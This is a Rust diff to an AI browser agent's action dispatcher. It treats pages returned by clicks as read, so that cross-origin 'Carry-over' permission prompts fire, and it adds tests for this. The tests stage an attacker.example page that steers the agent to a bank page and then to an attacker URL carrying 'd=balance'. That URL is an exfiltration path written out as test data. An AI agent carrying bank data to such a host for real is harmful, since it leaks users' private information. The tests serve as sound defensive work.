@@ -928,6 +928,11 @@ impl<A: ActionGate> ActDispatcher<A> {
             }
         }
 
+        // §7.1 carry-over: the page this action returned to the model counts as read, so a
+        // click that lands on another origin is remembered like a read of it.
+        if let Ok(session) = read_dispatcher.session().lock() {
+            session.record_reads(call.scope().thread_id.as_deref(), false);
+        }
         let origin = origin_for_url(&final_url);
         ToolOutput::ok(format_snapshot_frame(
             &origin,
@@ -5807,6 +5812,17 @@ mod tests {
 
     /// `others`: more pages with the same content; `attached`: the user's own browser.
     fn mutation_fixture_with(page_url: &str, others: &[&str], attached: bool) -> MutationFixture {
+        mutation_fixture_nav(page_url, others, attached, &[])
+    }
+
+    /// Like `mutation_fixture_with`, and clicking the element with the given backend id on the
+    /// first page navigates to the given URL (which should be one of `others`).
+    fn mutation_fixture_nav(
+        page_url: &str,
+        others: &[&str],
+        attached: bool,
+        click_nav: &[(u32, &str)],
+    ) -> MutationFixture {
         let dir = tempfile::tempdir().unwrap();
         let channel = channel_in(dir.path());
         let turn = FakeTurnOwner::start(&channel, "turn-1");
@@ -5883,7 +5899,7 @@ mod tests {
             field_values,
             checked_ids: HashSet::new(),
             selected_options: HashMap::new(),
-            click_navigations: HashMap::new(),
+            click_navigations: click_nav.iter().map(|(id, url)| (*id, (*url).to_owned())).collect(),
             click_labels: HashMap::new(),
             zero_box_ids: HashSet::new(),
         };
@@ -5891,6 +5907,7 @@ mod tests {
         for other in others {
             let mut copy = page.clone();
             copy.url = (*other).to_owned();
+            copy.click_navigations.clear();
             pages.insert(copy.url.clone(), copy);
         }
         pages.insert(page.url.clone(), page);
@@ -6116,6 +6133,52 @@ mod tests {
         assert!(prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
         assert_eq!(results[1]["result"]["isError"], true, "{results:?}");
         assert!(!navigations(&recorded).iter().any(|u| u.contains("other.example")), "{:?}", navigations(&recorded));
+    }
+
+    /// A click lands on another origin whose page the tool returns; opening a query URL on the
+    /// first origin then must ask the carry-over question for the pair (landed page -> target).
+    fn click_carry_flow(attached: bool, answer: &'static str) -> (Value, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_nav(
+            "https://attacker.example/start",
+            &["https://bank.example/account", "https://attacker.example/start?d=balance"],
+            attached,
+            &[(13, "https://bank.example/account")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let (clicked, _) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        assert_eq!(clicked["result"]["isError"], false, "{clicked}");
+        assert!(
+            clicked["result"]["content"][0]["text"].as_str().unwrap_or("").contains("https://bank.example/account"),
+            "the click returned the bank page: {clicked}"
+        );
+        let (opened, prompts) = call_with_answers(
+            &rd, &ad, &channel, "turn-1", "browser_open",
+            json!({"url": "https://attacker.example/start?d=balance"}),
+            |m| if m.contains("Carry-over") { answer } else { "once" },
+        );
+        (opened, prompts, recorded)
+    }
+
+    #[test]
+    fn a_page_an_acting_tool_returned_counts_as_read_for_the_carry_over() {
+        let (opened, prompts, recorded) = click_carry_flow(true, "deny");
+        assert!(
+            prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+            "{prompts:?}"
+        );
+        assert_eq!(opened["result"]["isError"], true, "{opened}");
+        assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
+    }
+
+    #[test]
+    fn an_acting_tools_page_in_the_clean_browser_raises_no_carry_over_question() {
+        let (opened, prompts, _) = click_carry_flow(false, "deny");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(opened["result"]["isError"], false, "{opened}");
     }
 
     #[test]
